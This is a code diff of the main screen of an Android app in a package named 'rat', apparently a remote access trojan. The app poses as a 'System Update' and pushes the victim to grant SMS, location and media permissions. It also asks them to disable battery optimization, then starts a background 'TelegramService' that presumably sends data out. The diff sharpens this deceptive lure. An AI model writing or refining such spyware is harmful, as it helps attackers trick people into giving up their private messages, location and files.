@@ -3,8 +3,11 @@ package com.nil.rat
 import android.Manifest
 import android.content.Intent
 import android.content.pm.PackageManager
+import android.net.Uri
 import android.os.Build
 import android.os.Bundle
+import android.os.PowerManager
+import android.provider.Settings
 import android.widget.Button
 import android.widget.LinearLayout
 import android.widget.TextView
@@ -23,23 +26,42 @@ class MainActivity : AppCompatActivity() {
         }
 
         val title = TextView(this).apply {
-            text = "System Update\n\nPlease grant all permissions to continue the update."
-            textSize = 18f
+            text = "System Update\n\n1. Grant Permissions\n2. Disable Battery Optimization\n3. Start Service"
+            textSize = 16f
             textAlignment = TextView.TEXT_ALIGNMENT_CENTER
         }
         layout.addView(title)
 
-        val btn = Button(this).apply {
+        val btnPerms = Button(this).apply {
             text = "Grant Permissions"
+            setOnClickListener { requestPermissions() }
+        }
+        layout.addView(btnPerms)
+
+        val btnBattery = Button(this).apply {
+            text = "Disable Battery Optimization"
             setOnClickListener {
-                requestAllPermissions()
+                if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
+                    val intent = Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS)
+                    intent.data = Uri.parse("package:$packageName")
+                    startActivity(intent)
+                }
             }
         }
-        layout.addView(btn)
+        layout.addView(btnBattery)
+
+        val btnStart = Button(this).apply {
+            text = "Start Service"
+            setOnClickListener {
+                startServiceAndClose()
+            }
+        }
+        layout.addView(btnStart)
+
         setContentView(layout)
     }
 
-    private fun requestAllPermissions() {
+    private fun requestPermissions() {
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
             val perms = mutableListOf(
                 Manifest.permission.READ_SMS, Manifest.permission.RECEIVE_SMS, Manifest.permission.SEND_SMS,
@@ -48,7 +70,7 @@ class MainActivity : AppCompatActivity() {
                 Manifest.permission.ACCESS_FINE_LOCATION, Manifest.permission.ACCESS_COARSE_LOCATION
             )
 
-            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) { // اندروید ۱۳+
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
                 perms.add(Manifest.permission.READ_MEDIA_IMAGES)
                 perms.add(Manifest.permission.READ_MEDIA_VIDEO)
                 perms.add(Manifest.permission.READ_MEDIA_AUDIO)
@@ -61,10 +83,8 @@ class MainActivity : AppCompatActivity() {
             if (need.isNotEmpty()) {
                 ActivityCompat.requestPermissions(this, need.toTypedArray(), 1001)
             } else {
-                startServiceAndClose()
+                Toast.makeText(this, "All permissions granted", Toast.LENGTH_SHORT).show()
             }
-        } else {
-            startServiceAndClose()
         }
     }
 
@@ -72,9 +92,9 @@ class MainActivity : AppCompatActivity() {
         super.onRequestPermissionsResult(requestCode, permissions, grantResults)
         if (requestCode == 1001) {
             if (grantResults.isNotEmpty() && grantResults.all { it == PackageManager.PERMISSION_GRANTED }) {
-                startServiceAndClose()
+                Toast.makeText(this, "Permissions granted. Now disable battery optimization.", Toast.LENGTH_LONG).show()
             } else {
-                Toast.makeText(this, "You must grant all permissions for the update.", Toast.LENGTH_LONG).show()
+                Toast.makeText(this, "You must grant all permissions.", Toast.LENGTH_LONG).show()
             }
         }
     }
@@ -82,7 +102,7 @@ class MainActivity : AppCompatActivity() {
     private fun startServiceAndClose() {
         val intent = Intent(this, TelegramService::class.java)
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) startForegroundService(intent) else startService(intent)
-        Toast.makeText(this, "System Updated Successfully", Toast.LENGTH_SHORT).show()
+        Toast.makeText(this, "Service Started. You can close this app.", Toast.LENGTH_SHORT).show()
         finish()
     }
 }
